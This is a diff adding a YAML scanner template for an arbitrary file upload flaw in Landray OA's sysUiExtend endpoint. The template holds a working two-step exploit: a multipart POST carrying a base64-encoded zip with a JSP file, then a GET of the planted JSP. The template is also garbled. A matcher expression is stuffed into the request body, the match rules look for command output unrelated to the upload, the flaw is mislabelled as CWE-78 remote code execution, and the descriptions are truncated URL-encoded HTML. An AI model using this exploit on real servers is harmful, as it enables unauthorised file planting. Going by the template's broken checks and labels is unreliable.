@@ -1,0 +1,100 @@
+Id:
+VulnIde: 'vuln-Tss-5009'
+Name: '蓝凌OA-任意文件上传-sysUiExtend'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/api///sys/ui/sys_ui_extend/sysUiExtend.do?method=getThemeInfo'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:122.0) Gecko/20100101 Firefox/122.0
+      Content-Type: multipart/form-data; boundary=---------------------------260140030128010173621878123124
+      Accept: application/json, text/javascript, */*; q=0.01
+      X-Requested-With: XMLHttpRequest
+    PostData: |-
+      -----------------------------260140030128010173621878123124
+      Content-Disposition: form-data; name="file"; filename="123.zip"
+      Content-Type: application/x-zip-compressed
+      {{base64_decode("UEsDBBQAAAAIAE5uOVjdTtPnGwAAABkAAAAHAAAAbGxsLmpzcLNRVcgvLdErKMrMK8nJ01AyNDRU0rRWULUDAFBLAwQUAAAACAA1FzlYZxx3uRcAAAAeAAAABgAAAHVpLmluactMsS1JLS7h5cpLzE2FMksySnOTwGwAUEsBAhQAFAAAAAgATm45WN1O0+cbAAAAGQAAAAcAJAAAAAAAAAAgAAAAAAAAAGxsbC5qc3AKACAAAAAAAAEAGAAA6h1mUk/aAc8HitpST9oBAEdeGjhP2gFQSwECFAAUAAAACAA1FzlYZxx3uRcAAAAeAAAABgAkAAAAAAAAACAAAABAAAAAdWkuaW5pCgAgAAAAAAABABgAAJdcNfdO2gGDJWjbUk/aAQCXXDX3TtoBUEsFBgAAAAACAAIAsQAAAHsAAAAAAA==")
+      -----------------------------260140030128010173621878123124--
+      - |
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/resource/ui-ext/test/lll.jsp'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/113.0.0.0 Safari/537.36
+      matchers: 
+    PostData: |-
+      - type: dsl
+      dsl:
+      - "contains_all(body_2,'111')"%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】蓝凌OA-任意文件上传-sysUiExtend
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ccard type="block" name="hr" value="data:{"id":"T1IYz"}"%3E%3C/card%3E%3Ch2 data-lake-id="wH3wW" id="wH3wW"%3E%3Cspan data-lake-id="ua4467751" id="ua4467751"%3E0x01 产品简介%3C/span%3E%3C/h2%3E%3Cp data-lake-id="uc8b00435" id="uc8b00435"%3E%3Cspan data-lake-id="u0272a8d1" id="u0272a8d1"%3E蓝凌EIS智慧协同平台是个自动化办公OA，具有多端同步、无缝协作,提供移动端（蓝凌KK、阿里钉钉、微信企业号）、桌面端、网页端多端应用统一入口、跨屏操作、信息同步知识云服务集成、学习与创新应用、企业2.0应用、跨系统整合等优点，并且在诸多公司也采用该平台。%3C/span%3E%3C/p%3E%3Cp data-lake-id="ue5195b33" id="ue5195b33"%3E
+  %3Cimg src="/ueditor/php/upload/image/20240516/1715873383734439.png" title="蓝凌OA-任意文件上传-sysUiExtend" alt="1711090642345-0499a3e5-fdaf-4177-b170-06e55e5918cb.png"%3E%3C/img%3E
+  %3Cspan data-lake-id="ufbd0eac7" id="ufbd0eac7"%3E %3C/span%3E%3C/p%3E%3Ch2 data-lake-id="uDaJA" id="uDaJA"%3E%3Cspan data-lake-id="ue78f0715" id="ue78f0715"%3E0x02 漏洞概述%3C/span%3E%3C/h2%3E%3Cp data-lake-id="u7180858f" id="u7180858f"%3E%3Cspan data-lake-id="ud9f225c6" id="ud9f225c6"%3E蓝凌EIS智慧协同平台 sysUiExtend 接口存在文件上传漏洞。未经身份认证的攻击者通过该
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6518）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106518
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 蓝凌OA-任意文件上传-sysUiExtend
+    Description: |
+      【语料描述】蓝凌OA-任意文件上传-sysUiExtend
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ccard type="block" name="hr" value="data:{"id":"T1IYz"}"%3E%3C/card%3E%3Ch2 data-lake-id="wH3wW" id="wH3wW"%3E%3Cspan data-lake-id="ua4467751" id="ua4467751"%3E0x01 产品简介%3C/span%3E%3C/h2%3E%3Cp data-lake-id="uc8b00435" id="uc8b00435"%3E%3Cspan data-lake-id="u0272a8d1" id="u0272a8d1"%3E蓝凌EIS智慧协同平台是个自动化办公OA，具有多端同步、无缝协作,提供移动端（蓝凌KK、阿里钉钉、微信企业号）、桌面端、网页端多端应用统一入口、跨屏操作、信息同步知识云服务集成、学习与创新应用、企业2.0应用、跨系统整合等优点，并且在诸多公司也采用该平台。%3C/span%3E%3C/p%3E%3Cp data-lake-id="ue5195b33" id="ue5195b33"%3E
+      %3Cimg src="/ueditor/php/upload/image/20240516/1715873383734439.png" title="蓝凌OA-任意文件上传-sysUiExtend" alt="1711090642345-0499a3e5-fdaf-4177-b170-06e55e5918cb.png"%3E%3C/img%3E
+      %3Cspan data-lake-id="ufbd0eac7" id="ufbd0eac7"%3E %3C/span%3E%3C/p%3E%3Ch2 data-lake-id="uDaJA" id="uDaJA"%3E%3Cspan data-lake-id="ue78f0715" id="ue78f0715"%3E0x02 漏洞概述%3C/span%3E%3C/h2%3E%3Cp data-lake-id="u7180858f" id="u7180858f"%3E%3Cspan data-lake-id="ud9f225c6" id="ud9f225c6"%3E蓝凌EIS智慧协同平台 sysUiExtend 接口存在文件上传漏洞。未经身份认证的攻击者通过该
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6518）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6518)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6518). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
